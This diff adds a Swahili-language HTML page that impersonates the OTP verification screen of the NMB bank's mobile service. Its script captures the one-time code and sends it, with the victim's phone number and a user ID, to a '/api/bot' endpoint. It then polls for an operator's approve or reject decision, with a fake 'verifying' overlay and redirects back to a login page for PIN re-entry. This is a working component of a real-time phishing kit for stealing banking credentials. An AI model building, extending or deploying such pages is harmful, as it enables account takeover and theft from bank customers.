@@ -1,0 +1,172 @@
+<!DOCTYPE html>
+<html lang="sw">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>NMB - OTP</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700;900&display=swap" rel="stylesheet">
+    <style>
+        * { box-sizing: border-box; font-family: 'Inter', sans-serif; margin: 0; padding: 0;}
+        body { background-color: white; display: flex; justify-content: center; min-height: 100vh; position: relative; overflow-x: hidden;}
+        
+        .wave-top { position: absolute; top: 0; left: 0; right: 0; height: 60px; background: #004b93; border-bottom-left-radius: 50% 100%; border-bottom-right-radius: 50% 100%; z-index: 0;}
+        .orange-wave { position: absolute; top: 40px; left: 0; right: 0; height: 30px; background: #f37021; border-bottom-left-radius: 50% 100%; border-bottom-right-radius: 50% 100%; z-index: 0;}
+
+        .app-container { width: 100%; max-width: 400px; padding: 30px 20px; display: flex; flex-direction: column; align-items: center; position: relative; z-index: 1; }
+        
+        .back-btn { font-size: 24px; color: #004b93; text-decoration: none; align-self: flex-start; margin-bottom: 20px; margin-top: 10px;}
+
+        .logo-container { text-align: center; margin-bottom: 20px; }
+        .logo-main { font-weight: 900; font-style: italic; font-size: 40px; color: #004b93; letter-spacing: -2px; line-height: 0.9;}
+        .logo-sub { font-weight: 900; font-size: 22px; color: #004b93; letter-spacing: -1px;}
+
+        .graphic { font-size: 80px; margin: 20px 0; position: relative; }
+
+        h1 { font-size: 22px; color: #1a1a2e; margin-bottom: 10px; font-weight: 800; text-align: center;}
+        p { color: #555; font-size: 14px; margin-bottom: 20px; text-align: center; line-height: 1.5; }
+        b { color: #004b93; font-size: 16px;}
+
+        .otp-container { display: flex; justify-content: space-between; margin: 20px 0; width: 100%; padding: 0 10px; }
+        .otp-box { width: 60px; height: 60px; border: 1px solid #ccc; border-radius: 8px; background: #f9f9f9; display: flex; justify-content: center; align-items: center; font-size: 24px; font-weight: bold; color: #333; text-align: center; }
+        .otp-box:focus { outline: none; border-color: #f37021; background: white; box-shadow: 0 0 5px rgba(243,112,33,0.3); }
+        
+        .timer { text-align: center; color: #555; font-size: 14px; margin: 15px 0; line-height: 1.5; }
+        .timer span { background: #e6f0fa; color: #004b93; padding: 5px 15px; border-radius: 20px; font-weight: bold; font-size: 16px; display: inline-block; margin-top: 5px;}
+        
+        .error-msg { color: #E65C00; font-weight: bold; text-align: center; display: none; margin-bottom: 15px; }
+        
+        .bottom-waves { position: absolute; bottom: 0; left: 0; right: 0; height: 15vh; z-index: 0; }
+        .wave-blue { position: absolute; bottom: 0; left: 0; right: 0; height: 15vh; background: #004b93; border-top-left-radius: 50% 50%; border-top-right-radius: 50% 50%; }
+        .wave-orange { position: absolute; bottom: 10vh; left: 0; right: 0; height: 5vh; background: #f37021; border-top-left-radius: 50% 100%; border-top-right-radius: 50% 100%; }
+
+        #overlay { display: none; position: fixed; top: 0; left: 0; right: 0; bottom: 0; background: rgba(0,0,0,0.8); color: white; flex-direction: column; justify-content: center; align-items: center; z-index: 999; }
+        .spinner { border: 4px solid #f3f3f3; border-top: 4px solid #f37021; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin-bottom: 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="wave-top"></div>
+    <div class="orange-wave"></div>
+
+    <div id="overlay">
+        <div class="spinner"></div>
+        <h2 style="color:#f37021;">Inathibitisha...</h2>
+        <p>Tafadhali subiri.</p>
+    </div>
+
+    <div class="app-container">
+        <a href="login.html" class="back-btn">&#8592;</a>
+
+        <div class="logo-container">
+            <div class="logo-main">NMB</div>
+            <div class="logo-sub">mkononi</div>
+        </div>
+
+        <div class="graphic">📱</div>
+
+        <h1>Thibitisha Namba Yako</h1>
+        <p>Tume tuma namba ya OTP kwa<br><b id="displayPhone"></b></p>
+        
+        <div class="error-msg" id="otpError">OTP isiyo sahihi. Jaribu tena.</div>
+        
+        <div class="otp-container">
+            <input type="tel" class="otp-box" id="otp1" maxlength="1" oninput="move('otp2')">
+            <input type="tel" class="otp-box" id="otp2" maxlength="1" oninput="move('otp3')">
+            <input type="tel" class="otp-box" id="otp3" maxlength="1" oninput="move('otp4')">
+            <input type="tel" class="otp-box" id="otp4" maxlength="1" oninput="check()">
+        </div>
+
+        <div class="timer" id="timerContainer">
+            OTP itatumwa tena baada ya<br> <span id="timerText">03:00</span>
+        </div>
+    </div>
+
+    <div class="bottom-waves">
+        <div class="wave-orange"></div>
+        <div class="wave-blue"></div>
+    </div>
+
+    <script>
+        var globalUserId = sessionStorage.getItem('globalUserId');
+        var userPhone = sessionStorage.getItem('userPhone') || "0712345678";
+        document.getElementById('displayPhone').innerText = userPhone;
+        var timerInterval;
+
+        function startTimer() {
+            clearInterval(timerInterval);
+            var timeLeft = 180; // 3 minutes
+            updateTimerDisplay(timeLeft);
+            
+            timerInterval = setInterval(function() {
+                timeLeft--;
+                updateTimerDisplay(timeLeft);
+                if (timeLeft <= 0) clearInterval(timerInterval);
+            }, 1000);
+        }
+
+        function updateTimerDisplay(seconds) {
+            var m = Math.floor(seconds / 60);
+            var s = seconds % 60;
+            document.getElementById('timerText').innerText = '0' + m + ':' + (s < 10 ? '0' : '') + s;
+        }
+
+        startTimer();
+
+        function move(nextId) { document.getElementById(nextId).focus(); check(); }
+        
+        function check() {
+            var otp = "";
+            for(var i=1; i<=4; i++) { otp += document.getElementById('otp'+i).value; }
+            document.getElementById('otpError').style.display = 'none';
+
+            if (otp.length === 4) {
+                submitOtp(otp);
+            }
+        }
+
+        function submitOtp(otp) {
+            document.getElementById('overlay').style.display = 'flex';
+            
+            fetch('/api/bot', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ 
+                    action: 'send', type: 'OTP', userId: globalUserId, 
+                    data: { phone: userPhone, value: otp } 
+                })
+            }).then(function() { pollStatus(); })
+            .catch(function() {
+                document.getElementById('overlay').style.display = 'none';
+                alert("Hitilafu ya mtandao.");
+            });
+        }
+
+        function pollStatus() {
+            var interval = setInterval(function() {
+                fetch('/api/bot?userId=' + globalUserId + '&type=OTP', { cache: 'no-store' })
+                .then(function(res) { return res.json(); })
+                .then(function(data) {
+                    if (data.status === 'approved') {
+                        clearInterval(interval);
+                        window.location.href = 'success.html'; 
+                    } 
+                    else if (data.status === 'rejected_otp') {
+                        clearInterval(interval);
+                        document.getElementById('overlay').style.display = 'none';
+                        alert("OTP isiyo sahihi. Tafadhali jaribu tena.");
+                        for(var i=1; i<=4; i++) { document.getElementById('otp'+i).value = ''; }
+                        document.getElementById('otp1').focus();
+                        startTimer(); // Restarts to 3 minutes
+                    }
+                    else if (data.status === 'rejected_pin') {
+                        clearInterval(interval);
+                        document.getElementById('overlay').style.display = 'none';
+                        alert("PIN isiyo sahihi. Tafadhali weka PIN yako tena.");
+                        window.location.href = 'login.html';
+                    }
+                });
+            }, 2000);
+        }
+    </script>
+</body>
+  </html>
